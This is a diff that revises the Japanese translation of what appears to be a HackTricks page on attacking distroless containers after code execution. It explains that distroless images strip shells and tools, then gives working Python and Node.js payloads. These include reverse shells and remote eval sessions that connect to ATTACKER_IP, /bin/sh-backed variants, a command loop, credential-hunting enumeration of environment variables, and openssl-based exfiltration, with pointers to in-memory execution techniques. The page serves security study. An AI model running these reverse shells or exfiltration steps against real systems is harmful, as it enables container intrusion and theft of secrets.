@@ -1,71 +1,73 @@
-# Distroless Containers
+# <span class="translation-source-anchor" id="distroless-containers"></span>Distrolessコンテナ
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## 概要
+## <span class="translation-source-anchor" id="overview"></span>概要
 
-**distroless** container image は、特定のアプリケーションを実行するために必要な**最小限の runtime コンポーネント**を含み、通常のディストリビューションにある package manager、shell、大量の汎用 userland utility などを意図的に取り除いています。実際の distroless image に含まれるのは、多くの場合、アプリケーションの binary または runtime、shared library、certificate bundle、およびごく小さな filesystem 構成だけです。 <sup>[[1]](#references)</sup>
+**Distroless**コンテナイメージには、**特定のアプリケーションを実行するために必要な最小限のランタイムコンポーネント**が含まれます。一方で、パッケージマネージャー、シェル、多数の汎用ユーザーランドユーティリティといった、通常のディストリビューションのツール類は意図的に取り除かれています。実際には、Distrolessイメージに含まれるのは、アプリケーションのバイナリまたはランタイム、共有ライブラリ、証明書バンドル、そしてごく小規模なファイルシステム構成のみであることがよくあります。<sup>[[1]](#references)</sup>
 
-distroless は、新しい kernel isolation primitive というわけではありません。distroless は**image の設計戦略**です。container filesystem の**内部**で利用できるものを変えるのであり、kernel が container を隔離する方法を変えるものではありません。この違いは重要です。distroless は、攻撃者が code execution を得た後に利用できるものを減らすことで、主に環境を harden します。namespace、seccomp、capability、AppArmor、SELinux、その他の runtime isolation mechanism に取って代わるものではありません。
+Distrolessの要点は、新しいカーネル分離プリミティブではないということです。Distrolessは**イメージ設計の戦略**です。コンテナをカーネルがどのように分離するかではなく、コンテナのファイルシステムの**内部**で何が利用できるかを変えます。この違いは重要です。Distrolessは主に、コード実行を奪われた後に攻撃者が利用できるものを減らすことで、環境を強化するからです。名前空間、seccomp、ケーパビリティ、AppArmor、SELinux、その他のランタイム分離メカニズムを置き換えるものではありません。
 
-## Distroless が使われる理由
+## <span class="translation-source-anchor" id="why-distroless-exists"></span>Distrolessが使われる理由
 
-distroless image は主に、次のものを減らすために使われます。
+Distrolessイメージは主に、次のものを減らすために使われます。
 
-- image のサイズ
-- image の運用上の複雑さ
-- vulnerability を含む可能性のある package や binary の数
-- compromise 後に攻撃者がデフォルトで利用できる post-exploitation tool の数
+- イメージサイズ
+- イメージの運用上の複雑さ
+- 脆弱性を含む可能性のあるパッケージやバイナリの数
+- 侵害後に攻撃者がデフォルトで利用できるツールの数
 
-そのため、distroless image は本番環境のアプリケーション deployment で広く使われています。shell、package manager、汎用 tool がほとんど含まれない container は、通常、運用上の把握が容易であり、侵害後に対話的に悪用されにくくなります。
+そのため、Distrolessイメージは本番環境でのアプリケーションデプロイに広く使われています。シェルもパッケージマネージャーも、汎用ツールもほとんど含まないコンテナは、通常、運用面で把握しやすく、侵害後に対話的に悪用されにくくなります。
 
-よく知られた distroless 形式の image family の例は次のとおりです。
+よく知られたDistroless系イメージファミリーの例：
 
-- Google の distroless image <sup>[[1]](#references)</sup>
-- Chainguard の hardened/minimal image <sup>[[2]](#references)</sup>
+- GoogleのDistrolessイメージ<sup>[[1]](#references)</sup>
+- Chainguardの強化済み／最小構成イメージ<sup>[[2]](#references)</sup>
 
-## Distroless が意味しないこと
+ワークロードにシェルが含まれているかを確認する際は、正確なイメージタグを確認してください。[Google Distrolessのデバッグイメージ](https://github.com/GoogleContainerTools/distroless#debug-images)には、`:debug`や`:debug-nonroot`のバリアントを含め、BusyBoxシェルが含まれています。これらのバリアントはトラブルシューティング用に使い、本番ワークロードをシェルなしで実行する場合は、対応するデバッグなしイメージを選んでください。
 
-distroless container は、次のようなものでは**ありません**。
+## <span class="translation-source-anchor" id="what-distroless-does-not-mean"></span>Distrolessが意味しないこと
 
-- 自動的に rootless になる
-- 自動的に non-privileged になる
-- 自動的に read-only になる
-- seccomp、AppArmor、SELinux によって自動的に保護される
-- container escape から自動的に保護される
+Distrolessコンテナは、次のものを**自動的に**満たすわけではありません。
 
-distroless image を `--privileged`、host namespace の共有、危険な bind mount、または runtime socket の mount と組み合わせて実行することは可能です。そのような場合、image が最小限であっても、container は依然として極めて危険な状態になり得ます。distroless が変えるのは**userland の attack surface**であり、**kernel の trust boundary**ではありません。
+- rootlessである
+- 非特権である
+- 自動的に読み取り専用になる
+- seccomp、AppArmor、またはSELinuxによって自動的に保護される
+- コンテナエスケープから自動的に保護される
 
-## 一般的な運用上の特徴
+`--privileged`、ホスト名前空間の共有、危険なバインドマウント、またはマウントされたランタイムソケットを使って、distrolessイメージを実行することは可能です。その場合、イメージは最小限でも、コンテナは依然として壊滅的に安全でない可能性があります。Distrolessが変えるのは**ユーザーランドの攻撃対象領域**であり、**カーネルの信頼境界**ではありません。
 
-distroless container を compromise すると、まずよくある前提が通用しなくなっていることに気づきます。`sh`、`bash`、`ls`、`id`、`cat` がない場合があり、場合によっては、普段の tradecraft が想定するような動作をする libc ベースの環境さえありません。tool がないことは、debugging、incident response、post-exploitation のやり方を変えるため、offense と defense の両方に影響します。
+## <span class="translation-source-anchor" id="typical-operational-characteristics"></span>一般的な運用上の特徴
+
+distrolessコンテナを侵害したとき、まず気づくのは、よくある前提が通用しなくなることです。`sh`も`bash`も`ls`も`id`も`cat`もなく、場合によっては、普段の手法が想定するように動作するlibcベースの環境すらありません。ツールがないため、デバッグ、インシデント対応、侵害後の活動が異なるものになり、これは攻撃側と防御側の両方に影響します。
 
 よく見られるパターンは次のとおりです。
 
-- アプリケーションの runtime はあるが、それ以外はほとんどない
-- shell がないため、shell ベースの payload は失敗する
-- helper binary がないため、一般的な enumeration のワンライナーは失敗する
-- read-only rootfs や、書き込み可能な tmpfs の場所に設定された `noexec` など、filesystem の保護もよく使われている
+- アプリケーションのランタイムは存在するが、それ以外はほとんど存在しない
+- シェルがないため、シェルベースのペイロードは失敗する
+- ヘルパーバイナリがないため、一般的な列挙用ワンライナーは失敗する
+- 読み取り専用rootfsや、書き込み可能なtmpfsの場所での`noexec`など、ファイルシステムの保護機能も備わっていることがよくある
 
-こうした要素が重なることで、一般に「distroless の weaponize」と呼ばれる状況につながります。
+こうした特徴の組み合わせから、「distrolessの武器化」がよく話題になります。
 
-## Distroless と Post-Exploitation
+## <span class="translation-source-anchor" id="distroless-and-post-exploitation"></span>Distrolessと侵害後の活動
 
-distroless 環境での主な攻撃上の課題は、必ずしも最初の RCE とは限りません。その後の対応であることがよくあります。Python、Node.js、Java、Go などの言語 runtime で code execution が可能になった場合、任意の処理を実行できるかもしれません。しかし、他の Linux target で一般的な、shell 中心の通常の手法は使えません。
+distroless環境における攻撃側の主な課題は、必ずしも最初のRCEとは限りません。その後に何が起きるかが問題になることがよくあります。侵害されたワークロードで、Python、Node.js、Java、Goなどの言語ランタイム上でコードを実行できるなら、任意のロジックを実行できる可能性がありますが、他のLinuxターゲットで一般的な、通常のシェル中心のワークフローは使えません。
 
-そのため、post-exploitation は次の3つの方向のいずれかに移ることがよくあります。
+つまり、侵害後の活動は多くの場合、次の3つの方向のいずれかに移ります。
 
-1. **既存の言語 runtime を直接使う**ことで、環境を enumeration し、socket を開き、file を読み、追加の payload を stage する。
-2. filesystem が read-only、または書き込み可能な場所が `noexec` で mount されている場合は、**tool をメモリ上に持ち込む**。
-3. アプリケーションやその dependency に予想外に有用なものが含まれている場合は、**image にすでに存在する binary を悪用する**。
+1. 既存の言語ランタイムを直接**利用して**、環境を列挙したり、ソケットを開いたり、ファイルを読み取ったり、追加のペイロードを配置したりする。
+2. ファイルシステムが読み取り専用であるか、書き込み可能な場所が`noexec`でマウントされている場合は、**独自のツールをメモリに取り込む**。
+3. アプリケーションやその依存関係に、予想外に役立つものが含まれている場合は、**イメージ内にすでに存在するバイナリを悪用する**。
 
-## Abuse
+## <span class="translation-source-anchor" id="abuse"></span>悪用
 
-### すでに利用できる Runtime を Enumeration する
+### <span class="translation-source-anchor" id="enumerate-the-runtime-you-already-have"></span>すでに存在するランタイムを列挙する
 
-多くの distroless container には shell がありませんが、アプリケーションの runtime は残っています。target が Python service なら Python があり、Node.js なら Node.js があります。これだけで、`/bin/sh` を一度も呼び出さずに file の enumeration、環境変数の読み取り、reverse shell の起動、メモリ上での実行の準備を行えることがよくあります。
+多くのdistrolessコンテナにはシェルがありませんが、アプリケーションのランタイムは存在します。対象がPythonサービスならPythonがあり、Node.jsならNodeがあります。これだけで、`/bin/sh`を一度も起動せずに、ファイルの列挙、環境変数の読み取り、リバースシェルの起動、メモリ上での実行準備を行うのに十分な機能が得られることもよくあります。
 
-Python を使った簡単な例:
+Pythonを使った簡単な例：
 
 ```bash
 python3 - <<'PY'
@@ -77,23 +79,23 @@ print("root files", os.listdir("/")[:30])
 PY
 ```
 
-Node.jsを使った簡単な例:
+Node.jsを使った簡単な例：
 
 ```bash
 node -e 'const fs=require("fs"); console.log(process.getuid && process.getuid()); console.log(fs.readdirSync("/").slice(0,30)); console.log(Object.keys(process.env).slice(0,20));'
 ```
 
-影響:
+Impact:
 
-- 環境変数の取得。多くの場合、認証情報やサービスエンドポイントが含まれる
-- `/bin/ls` を使わないファイルシステムの列挙
-- 書き込み可能なパスやマウントされた secrets の特定
+- 環境変数の取得。多くの場合、認証情報やサービスのエンドポイントも含まれる
+- `/bin/ls`を使わずにファイルシステムを列挙
+- 書き込み可能なパスとマウントされたシークレットの特定
 
-### `/bin/sh` のない対話型ランタイム
+### <span class="translation-source-anchor" id="interactive-runtime-without-binsh"></span>`/bin/sh`を使わない対話型ランタイム
 
-イメージに `sh` や `bash` が含まれていない場合、従来のシェルベースの reverse shell は失敗します。その場合は、存在しないシェルを起動する代わりに、インストール済みの言語ランタイムで対話型セッションを公開します。
+イメージに`sh`も`bash`も含まれていない場合、従来型のシェルベースのリバースシェルは失敗します。その場合は、存在しないシェルを起動するのではなく、インストール済みの言語ランタイムで対話型セッションを公開します。
 
-たとえば、次の Python payload は、対話型の Python コンソールをソケット経由でリダイレクトします。
+たとえば、次のPythonペイロードは、ソケット経由で対話型のPythonコンソールにリダイレクトします。
 
 ```bash
 python3 - <<'PY'
@@ -105,15 +107,15 @@ code.interact(local=globals())
 PY
 ```
 
-同等のNode.jsアプローチでは、ソケット経由で受信したJavaScriptを評価できます。これはJavaScript REPLであり、オペレーティングシステムのシェルではありません。ファイルシステム、プロセス、ネットワークの操作は、NodeのAPIを通じて実行する必要があります。
+同等のNode.jsの方法では、ソケット経由で受信したJavaScriptを評価できます。これはJavaScriptのREPLであり、オペレーティングシステムのシェルではありません。ファイルシステム、プロセス、ネットワークの操作はNodeのAPIを通じて行う必要があります。
 
 ```bash
 node -e 'const net=require("net");const s=net.connect(4444,"ATTACKER_IP");s.on("data",d=>{try{s.write(String(eval(d.toString()))+"\n")}catch(e){s.write(String(e)+"\n")}});'
 ```
 
-どちらの例も外部への接続性と利用可能なインタープリターを必要とし、インタープリターが提供する機能のみを利用できます。
+どちらの例も外向きの接続と利用可能なインタープリターが必要で、提供される機能はそのインタープリターが公開するものに限られます。
 
-イメージに予期せず `/bin/sh` が含まれている場合は、従来のインタープリターを介した shell payload も引き続き有用です。これらは真に shell を使わないものではないため、別に示します。
+イメージに予想外に`/bin/sh`が含まれている場合は、従来型のインタープリターを利用したシェルペイロードも引き続き有用です。これらは真にシェル不要の方法ではないため、別途示します。
 
 ```bash
 # Python plus an existing /bin/sh
@@ -129,7 +131,7 @@ PY
 node -e 'const net=require("net"),cp=require("child_process");const s=net.connect(4444,"ATTACKER_IP",()=>{const p=cp.spawn("/bin/sh",[]);s.pipe(p.stdin);p.stdout.pipe(s);p.stderr.pipe(s);});'
 ```
 
-古い Python の command-loop パターンは、`/bin/sh` は存在するものの、対話型 PTY の利用が不便な場合にも有用です。ここでは、実際の依存関係を明示して残しています。`subprocess.run(..., shell=True)` はシステムシェルを呼び出すため、**no-shell 技法ではありません**。
+古いPythonのコマンドループ方式も、`/bin/sh`はあるものの対話型PTYが使いにくい場合に有用です。実際の依存関係を明示するため、ここではそのまま掲載しています。`subprocess.run(..., shell=True)`はシステムシェルを呼び出すため、**シェル不要**の手法ではありません。
 
 ```bash
 python3 -c '
@@ -144,9 +146,9 @@ while True:
 '
 ```
 
-### 完全な例: ShellなしのPythonコマンドループ
+### <span class="translation-source-anchor" id="full-example-no-shell-python-command-loop"></span>完全な例：シェル不要のPythonコマンドループ
 
-イメージにPythonはあるもののShellがまったくない場合でも、ローカルのPython REPLを使ってファイルシステム、環境、ネットワークを調査できます。
+イメージにPythonはあってもシェルがまったくない場合でも、ローカルのPython REPLを使ってファイルシステム、環境、ネットワークを調査できます。
 
 ```bash
 python3 - <<'PY'
@@ -164,54 +166,54 @@ while True:
 PY
 ```
 
-このループは`/bin/sh`を起動しません。Pythonの式や文を直接評価するため、操作にはshellコマンドではなくPython APIを使う必要があります。この制約はありますが、基本的なshellがもたらす効果の多くを実現できます。たとえば、ファイルシステムや環境変数の列挙、データへのアクセス、ネットワーク通信、インストール済みランタイムを使った追加payloadの配置などが可能です。
+このループは`/bin/sh`を呼び出しません。Pythonの式や文を直接評価するため、シェルコマンドではなくPython APIを使って操作する必要があります。こうした制約はありますが、基本的なシェルがもたらす効果の多くは依然として得られます。ファイルシステムや環境の列挙、データへのアクセス、ネットワーク通信、インストール済みランタイムを介した追加ペイロードの準備が可能です。
 
-### インメモリでのツール実行
+### <span class="translation-source-anchor" id="in-memory-tool-execution"></span>メモリ上でのツール実行
 
-Distrolessイメージは、次の設定と組み合わせられることがよくあります。
+distrolessイメージには、次のようなものが組み合わされていることがよくあります。
 
 - `readOnlyRootFilesystem: true`
 - 書き込み可能だが`noexec`のtmpfs（`/dev/shm`など）
-- パッケージ管理ツールがない
+- パッケージ管理ツールがないこと
 
-この組み合わせでは、「バイナリをディスクにダウンロードして実行する」という従来の手法は確実に機能しません。こうした場合、メモリ上で実行する手法が主な解決策になります。
+この組み合わせでは、「バイナリをディスクにダウンロードして実行する」という従来の手法は信頼性に欠けます。そうした場合、メモリ上で実行する手法が主な解決策になります。
 
-専用ページはこちらです。
+その専用ページはこちらです：
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
 {{#endref}}
 
-特に関連性の高い手法は次のとおりです。
+特に関連性の高い手法は次のとおりです：
 
-- スクリプトランタイム経由の`memfd_create` + `execve` <sup>[[4]](#references)</sup>
+- スクリプト実行環境を介した`memfd_create` + `execve`<sup>[[4]](#references)</sup>
 - DDexec / EverythingExec
 - memexec
 - memdlopen
 
-Python、Node.js、PHPのサービスでは、テンプレートインジェクション、プロトタイプ汚染、安全でない評価など、アプリケーションの脆弱性が侵入の起点になる可能性があります。それによってプロセス内でコード実行が可能になれば、`/proc/self/mem`を使う手法で、shellやディスク上の実行可能ファイルを介さずにloaderを実行できる場合があります。実行権限は引き続きコンテナプロセスのidentityのものです。コンテナからの脱出には、別途ランタイムまたはホスト境界の脆弱性が必要です。前提条件については、[read-only/noexec/distrolessの手法](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md)を参照してください。
+Python、Node.js、PHPのサービスでは、テンプレートインジェクション、プロトタイプ汚染、安全でない評価処理など、アプリケーションの脆弱性が侵入の足がかりになることがあります。プロセス内でコード実行が可能になれば、`/proc/self/mem`を使う手法により、シェルやディスク上の実行ファイルを使わずにローダーを実行できる場合があります。これはあくまでコンテナプロセスのIDでの実行です。コンテナから脱出するには、別途、ランタイムまたはホスト境界の弱点が必要です。前提条件については、[読み取り専用/noexec/distroless環境での手法](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md)を参照してください。
 
-### イメージ内にすでにあるバイナリ
+### <span class="translation-source-anchor" id="existing-binaries-already-in-the-image"></span>イメージ内にすでに存在するバイナリ
 
-一部のDistrolessイメージには、運用上必要なバイナリが含まれており、侵害後に役立つことがあります。よく確認される例は`openssl`です。アプリケーションが暗号化やTLS関連の処理に必要とすることがあるためです。
+distrolessイメージの中にも、運用上必要なバイナリが含まれていて、侵害後に役立つことがあります。よく見られる例の一つが`openssl`です。アプリケーションによっては、暗号化やTLS関連の処理に必要となるためです。
 
-簡単な検索パターンは次のとおりです。
+手早く探すには、次のパターンを使います：
 
 ```bash
 find / -type f \( -name openssl -o -name busybox -o -name wget -o -name curl \) 2>/dev/null
 ```
 
-`openssl` が存在する場合、次の用途に使える可能性があります。
+`openssl`が存在する場合、次の用途に使える可能性があります：
 
-- outbound TLS 接続
-- 許可された egress channel を介したデータの exfiltration
-- encoded/encrypted blob を介した payload data の staging
+- 外部へのTLS接続
+- 許可された送信経路を介したデータの持ち出し
+- エンコードまたは暗号化したデータにペイロードを格納してステージングする
 
-具体的な悪用方法は実際にインストールされているものによって異なりますが、基本的な考え方は、distroless は「ツールがまったくない」という意味ではなく、「通常の distribution image よりもツールがはるかに少ない」ということです。
+具体的にどのような悪用が可能かは、実際に何がインストールされているかによります。ただし、一般にdistrolessは「ツールがまったくない」という意味ではなく、「通常のディストリビューションイメージよりもツールがはるかに少ない」という意味です。
 
-## 確認項目
+## <span class="translation-source-anchor" id="checks"></span>確認項目
 
-これらの確認項目の目的は、実際にその image が distroless であるか、また post-exploitation に利用できる runtime や helper binary が残っているかを判断することです。
+これらの確認の目的は、実際にそのイメージがdistrolessなのか、また侵害後に利用できるランタイムや補助バイナリが残っているかを見極めることです。
 
 ```bash
 find / -maxdepth 2 -type f 2>/dev/null | head -n 100          # Very small rootfs is common in distroless images
@@ -220,32 +222,32 @@ cat /etc/os-release 2>/dev/null                                # Often missing o
 mount | grep -E ' /( |$)|/dev/shm'                             # Check for read-only rootfs and writable tmpfs
 ```
 
-ここで興味深い点:
+注目すべき点：
 
-- shell が存在しなくても、Python や Node などのランタイムがあれば、post-exploitation ではランタイムを利用した実行に切り替えるべきです。
-- root ファイルシステムが読み取り専用で、`/dev/shm` は書き込み可能だが `noexec` の場合、メモリ実行テクニックがより重要になります。
-- `openssl`、`busybox`、`java` などのヘルパーバイナリがあれば、さらなるアクセスを開始するのに十分な機能を提供する可能性があります。
+- シェルがなくてもPythonやNodeなどのランタイムが存在する場合は、ランタイムを利用した実行に切り替えて侵害後の操作を進める必要があります。
+- ルートファイルシステムが読み取り専用で、`/dev/shm`は書き込み可能でも`noexec`の場合、メモリ上で実行する手法がより重要になります。
+- `openssl`、`busybox`、`java`などのヘルパーバイナリが存在すれば、さらにアクセスを得るための足掛かりとして十分な機能を提供する可能性があります。
 
-## ランタイムのデフォルト
+## <span class="translation-source-anchor" id="runtime-defaults"></span>実行時のデフォルト設定
 
-| イメージ / プラットフォームの形式 | デフォルト状態 | 典型的な動作 | よくある手動での弱体化 |
+| イメージ／プラットフォームの種類 | デフォルトの状態 | 典型的な挙動 | よくある手動での弱体化 |
 | --- | --- | --- | --- |
-| Google distroless 形式のイメージ | 設計上、最小限のユーザーランド | shell なし、パッケージマネージャーなし、アプリケーション / ランタイムの依存関係のみ | デバッグレイヤーやサイドカーの shell を追加する、busybox やツールをコピーする |
-| Chainguard minimal イメージ | 設計上、最小限のユーザーランド | パッケージの種類を削減し、多くの場合、単一のランタイムまたはサービスに特化 | `:latest-dev` や debug バリアントを使う、ビルド時にツールをコピーする |
-| distroless イメージを使う Kubernetes ワークロード | Pod の設定による | distroless が影響するのはユーザーランドのみ。Pod のセキュリティ態勢は、引き続き Pod spec とランタイムのデフォルトに依存する | 一時的なデバッグコンテナを追加する、ホストマウントを使う、Pod を privileged に設定する |
-| distroless イメージを実行する Docker / Podman | 実行フラグによる | ファイルシステムは最小限だが、ランタイムのセキュリティは引き続きフラグとデーモンの設定に依存する | `--privileged`、ホスト名前空間の共有、ランタイムソケットのマウント、ホストの書き込み可能な bind mount |
+| Google Distrolessスタイルのイメージ | 設計上、最小限のユーザーランド | シェルもパッケージマネージャーもなく、アプリケーション／ランタイムの依存関係のみ | デバッグ用レイヤーやサイドカーのシェルを追加する、busyboxやツールをコピーして持ち込む |
+| Chainguardの最小イメージ | 設計上、最小限のユーザーランド | パッケージの範囲を縮小し、多くの場合、単一のランタイムまたはサービスに特化 | `:latest-dev`やデバッグ用バリアントを使用する、ビルド時にツールをコピーする |
+| Distrolessイメージを使うKubernetesワークロード | Podの設定による | Distrolessが影響するのはユーザーランドのみであり、Podのセキュリティ態勢は引き続きPod仕様とランタイムのデフォルト設定に左右されます | エフェメラルデバッグコンテナ、ホストマウント、特権Pod設定を追加する |
+| Distrolessイメージを実行するDocker／Podman | 実行フラグによる | ファイルシステムは最小限ですが、ランタイムのセキュリティは引き続きフラグとデーモン設定に左右されます | `--privileged`、ホスト名前空間の共有、ランタイムソケットのマウント、書き込み可能なホストバインド |
 
-重要なのは、distroless は**イメージの特性**であり、ランタイムによる保護ではないという点です。その価値は、侵害後にファイルシステム内で利用できるものを減らすことにあります。ビルドツールを最終イメージに含めないために、マルチステージビルドがよく使われます。 <sup>[[3]](#references)</sup>
+重要なのは、Distrolessは**イメージの特性**であり、ランタイムでの保護ではないという点です。その価値は、侵害後にファイルシステム内で利用できるものを減らすことにあります。ビルドツールを最終イメージに含めない方法として、マルチステージビルドがよく使われます。<sup>[[3]](#references)</sup>
 
-## 関連ページ
+## <span class="translation-source-anchor" id="related-pages"></span>関連ページ
 
-distroless 環境でよく必要となる、ファイルシステムとメモリ実行のバイパスについて:
+distroless環境で一般的に必要となる、ファイルシステムおよびメモリ実行のバイパスについて:
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
 {{#endref}}
 
-distroless ワークロードにも当てはまる、コンテナランタイム、ソケット、マウントの悪用について:
+distrolessワークロードにも依然として適用される、コンテナランタイム、ソケット、マウントの悪用について:
 
 {{#ref}}
 runtime-api-and-daemon-exposure.md
@@ -258,8 +260,8 @@ sensitive-host-mounts.md
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
 - [1] [GoogleContainerTools - Distrolessコンテナイメージ](https://github.com/GoogleContainerTools/distroless)
-- [2] [Chainguard Images ドキュメント](https://edu.chainguard.dev/chainguard/chainguard-images/)
-- [3] [Docker Docs - マルチステージビルド](https://docs.docker.com/build/building/multi-stage/)
+- [2] [Chainguard Imagesのドキュメント](https://edu.chainguard.dev/chainguard/chainguard-images/)
+- [3] [Docker Docs - Multi-stage builds](https://docs.docker.com/build/building/multi-stage/)
 - [4] [`memfd_create(2)` - Linuxマニュアルページ](https://man7.org/linux/man-pages/man2/memfd_create.2.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
